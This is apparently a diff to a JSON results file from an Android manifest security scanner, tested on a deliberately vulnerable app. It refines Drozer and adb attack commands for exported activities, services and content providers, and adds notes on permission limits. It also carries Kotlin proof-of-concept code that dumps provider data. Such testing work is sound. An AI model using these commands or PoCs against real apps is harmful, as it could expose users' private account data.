@@ -329,7 +329,7 @@
           "has_default_category": true,
           "auto_verify": false,
           "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'manifestexploitable://open/transfer' com.manifestexploitable.app\"",
-          "drozer_command": "run app.activity.start --action android.intent.action.VIEW --data-uri manifestexploitable://open/transfer"
+          "drozer_command": "run app.activity.start --action android.intent.action.VIEW --data-uri manifestexploitable://open/transfer --component com.manifestexploitable.app com.manifestexploitable.app.DeepLinkActivity"
         },
         {
           "uri": "https://manifestexploitable.com/account/.*",
@@ -338,7 +338,7 @@
           "has_default_category": true,
           "auto_verify": false,
           "attack_command": "adb shell \"am start -W -a android.intent.action.VIEW -d 'https://manifestexploitable.com/account/test' com.manifestexploitable.app\"",
-          "drozer_command": "run app.activity.start --action android.intent.action.VIEW --data-uri https://manifestexploitable.com/account/test"
+          "drozer_command": "run app.activity.start --action android.intent.action.VIEW --data-uri https://manifestexploitable.com/account/test --component com.manifestexploitable.app com.manifestexploitable.app.DeepLinkActivity"
         }
       ]
     },
@@ -362,7 +362,7 @@
         "adb shell \"am start -n com.manifestexploitable.app/com.manifestexploitable.app.AdminPanelActivity\""
       ],
       "command_notes": [
-        "Needs com.manifestexploitable.app.ACCESS_ACCOUNTS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
+        "Needs com.manifestexploitable.app.ACCESS_ACCOUNTS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, and Drozer's agent holds only its own, so neither shows what another app can do."
       ],
       "drozer_commands": [
         "run app.activity.start --component com.manifestexploitable.app com.manifestexploitable.app.AdminPanelActivity"
@@ -453,7 +453,7 @@
         "adb shell \"am start-foreground-service -n com.manifestexploitable.app/com.manifestexploitable.app.DataSyncService -a com.manifestexploitable.app.action.SYNC\""
       ],
       "command_notes": [
-        "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app."
+        "'am startservice' and Drozer's app.service.start fail while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app."
       ],
       "drozer_commands": [
         "run app.service.start --component com.manifestexploitable.app com.manifestexploitable.app.DataSyncService --action com.manifestexploitable.app.action.SYNC"
@@ -513,6 +513,7 @@
           "writePermission": "com.manifestexploitable.app.ACCESS_ACCOUNTS"
         }
       ],
+      "command_notes": [],
       "poc_kotlin": "// PoC: query com.manifestexploitable.app.AccountsProvider from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.net.Uri, android.util.Log\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\nval uri = Uri.parse(\"content://com.manifestexploitable.app.accounts/\")\ncontentResolver.query(uri, null, null, null, null)?.use { cursor ->\n    while (cursor.moveToNext()) {\n        val row = (0 until cursor.columnCount).joinToString {\n            \"${cursor.getColumnName(it)}=${runCatching { cursor.getString(it) }.getOrNull()}\"\n        }\n        Log.d(\"PoC\", row)\n    }\n}"
     },
     {
@@ -555,6 +556,9 @@
             "run scanner.provider.traversal -a content://com.manifestexploitable.app.userdata/"
           ]
         }
+      ],
+      "command_notes": [
+        "Needs com.manifestexploitable.app.ACCESS_ACCOUNTS. adb shell and Drozer's agent usually don't hold it, so these commands fail with Permission Denial, and Drozer's scanners then report 'Not Vulnerable' without having tested. A PoC app that requests the permission can, if its level allows (see the PoC snippet)."
       ],
       "poc_kotlin": "// PoC: query com.manifestexploitable.app.UserDataProvider from another app. Kotlin, inside an Activity of the PoC app.\n// Imports: android.net.Uri, android.util.Log\n// The PoC app's AndroidManifest.xml needs:\n//   <queries><package android:name=\"com.manifestexploitable.app\" /></queries>\n//   <uses-permission android:name=\"com.manifestexploitable.app.ACCESS_ACCOUNTS\" />\nval uri = Uri.parse(\"content://com.manifestexploitable.app.userdata/\")\ncontentResolver.query(uri, null, null, null, null)?.use { cursor ->\n    while (cursor.moveToNext()) {\n        val row = (0 until cursor.columnCount).joinToString {\n            \"${cursor.getColumnName(it)}=${runCatching { cursor.getString(it) }.getOrNull()}\"\n        }\n        Log.d(\"PoC\", row)\n    }\n}"
     },
@@ -603,8 +607,8 @@
         "adb shell \"am start-foreground-service -n com.manifestexploitable.app/com.manifestexploitable.app.RemoteControlService\""
       ],
       "command_notes": [
-        "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
-        "Needs com.manifestexploitable.app.VIEW_TRANSACTIONS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
+        "'am startservice' and Drozer's app.service.start fail while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
+        "Needs com.manifestexploitable.app.VIEW_TRANSACTIONS. adb shell (uid 2000) holds some permissions apps can't get and lacks others, and Drozer's agent holds only its own, so neither shows what another app can do."
       ],
       "drozer_commands": [
         "run app.service.start --component com.manifestexploitable.app com.manifestexploitable.app.RemoteControlService"
@@ -665,8 +669,8 @@
         "adb shell \"am start-foreground-service -n com.manifestexploitable.app/com.manifestexploitable.app.SyncJobService\""
       ],
       "command_notes": [
-        "'am startservice' fails while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
-        "Needs android.permission.BIND_JOB_SERVICE. adb shell (uid 2000) holds some permissions apps can't get and lacks others, so the result from adb doesn't show what another app can do."
+        "'am startservice' and Drozer's app.service.start fail while the app is in the background (Android 8+): open the app first, or use 'am start-foreground-service'. A service that only allows binding needs a client app.",
+        "Needs android.permission.BIND_JOB_SERVICE. adb shell (uid 2000) holds some permissions apps can't get and lacks others, and Drozer's agent holds only its own, so neither shows what another app can do."
       ],
       "drozer_commands": [
         "run app.service.start --component com.manifestexploitable.app com.manifestexploitable.app.SyncJobService"
